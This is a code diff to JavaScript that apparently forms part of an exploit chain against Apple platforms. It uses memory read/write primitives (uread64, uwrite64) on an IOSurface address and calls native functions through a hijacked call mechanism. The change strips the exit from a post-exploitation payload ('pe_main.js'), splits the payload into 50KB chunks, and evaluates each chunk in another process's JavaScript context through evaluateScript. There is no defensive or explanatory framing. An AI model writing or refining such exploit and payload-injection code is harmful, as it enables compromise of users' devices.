@@ -8049,7 +8049,7 @@
     let iife_test_ios = uread64(surface_address + 0x3F80n);
     LOG(`[MPD] IIFE-TEST: ios[0x3F80]=${iife_test_ios.hex()} (expect 0x49494645 = IIFE)`);
 
-    // Convert pe_main.js to UTF-8, preprocess, and evaluate as single function
+    // Convert pe_main.js to UTF-8, preprocess for segmented eval
     let full_code = getJS('pe_main.js').replace(/[^\x00-\x7f]/g, function(c) { if (c === '—') return '--'; return '?'; });
     LOG(`[MPD] pe_main.js raw size: ${full_code.length} chars`);
 
@@ -8062,27 +8062,25 @@
     }
     full_code = strip_iife(full_code);
     full_code = full_code.split('/******/').join('');
-    // Remove exit(0n) in finally block
     full_code = full_code.split('// Post-Exp done.').join('/* done */');
     full_code = full_code.split('// Exiting the process.').join('/* exiting */');
     let last_exit_idx = full_code.lastIndexOf('exit(0n)');
     if (last_exit_idx !== -1) {
       full_code = full_code.substring(0, last_exit_idx) + '/* exit removed */' + full_code.substring(last_exit_idx + 9);
     }
-    // Wrap in function for JSC lazy compilation — parser defers function body parsing
-    full_code = 'function __pe_main() {\n' + full_code + '\n}\n__pe_main();\n';
     LOG(`[MPD] pe_main preprocessed: ${full_code.length} chars (${(full_code.length/1024).toFixed(0)}KB)`);
+
+    // Get surface address as hex string for injection into evaluated scripts
+    let sa_hex = '0x' + surface_address.toString(16);
+    LOG(`[MPD] surface_address for injection: ${sa_hex}`);
 
     let CFSTRINGGETLENGTH = func_resolve("CFStringGetLength");
     function mpd_fcall_health_check() {
-      let retval_ptr = surface_address + 0x428n;
       let test = mpd_fcall_internal(CALLOC, 1n, 8n, 0n, 0n, 0n, 0n, 0n, 0n, false, false, 5000n);
       if (test === 0xDEADn) {
-        LOG("[DIAG] fcall health check FAILED");
         setup_nativefcall_fcall();
         let test2 = mpd_fcall_internal(CALLOC, 1n, 8n, 0n, 0n, 0n, 0n, 0n, 0n, false, false, 5000n);
         if (test2 === 0xDEADn) return false;
-        return true;
       }
       return true;
     }
@@ -8105,25 +8103,55 @@
       let remote = surface_address_remote + offset;
       let cfstr = mpd_fcall(CFSTRINGCREATEWITHBYTES, kCFAllocatorDefault, remote, byteLen, kCFStringEncodingUTF8, 0n);
       let lenCheck = mpd_fcall(CFSTRINGGETLENGTH, cfstr);
-      LOG(`[MPD] EVAL: ${label} ${bytes.length}B cfstr=${cfstr.hex()} len=${lenCheck}`);
       if (lenCheck === 0xdeadn || lenCheck === 0n) return false;
       mpd_evaluateScript(ctx, cfstr);
-      LOG(`[MPD] EVAL: ${label} done`);
       return true;
     }
 
     let eval_base = 0x40000n;
     let chunk_size = 0x40000n;
 
-    // Single evaluateScript call with function wrapper
-    let ok = eval_code_on_mpd(full_code, 'pe_main_full', eval_base);
-    if (!ok) {
-      LOG("[MPD] EVAL: pe_main FAILED");
-    } else {
-      LOG("[MPD] EVAL: pe_main OK — waiting for markers...");
+    // Split into ~50KB chunks
+    let MAX_CHUNK = 50000;
+    let all_chunks = [];
+    let pos = 0;
+    while (pos < full_code.length) {
+      let end = Math.min(pos + MAX_CHUNK, full_code.length);
+      if (end < full_code.length) {
+        let nl = full_code.lastIndexOf('\n', end);
+        if (nl > pos + MAX_CHUNK / 2) end = nl + 1;
+      }
+      all_chunks.push(full_code.substring(pos, end));
+      pos = end;
+    }
+    LOG(`[MPD] Split into ${all_chunks.length} chunks: ${all_chunks.map(c => (c.length/1024).toFixed(0) + 'KB').join(', ')}`);
+
+    // Evaluate all chunks
+    let all_ok = true;
+    for (let i = 0; i < all_chunks.length; i++) {
+      // Inject IOSurface marker write into the last chunk before start()
+      let chunk = all_chunks[i];
+      if (i === all_chunks.length - 1) {
+        // Write a diagnostic marker to IOSurface before start() is called
+        chunk = chunk.replace(
+          'try {\n\tstart();',
+          'try {\n\tuwrite64(' + sa_hex + ' + 0x3F00n, 0x5354415254000000n);\n\tstart();'
+        );
+      }
+      let ok = eval_code_on_mpd(chunk, `chunk_${i}`, eval_base);
+      if (!ok) {
+        LOG(`[MPD] EVAL: chunk_${i} FAILED`);
+        all_ok = false;
+        break;
+      }
+      LOG(`[MPD] EVAL: chunk_${i} OK (${chunk.length}B)`);
     }
 
-    // Poll markers every 2s for up to 300s
+    if (all_ok) {
+      LOG("[MPD] EVAL: all chunks OK — checking markers...");
+    }
+
+    // Poll markers
     let poll_start = Date.now();
     let pe_marker0 = 0n;
     let pe_marker1 = 0n;
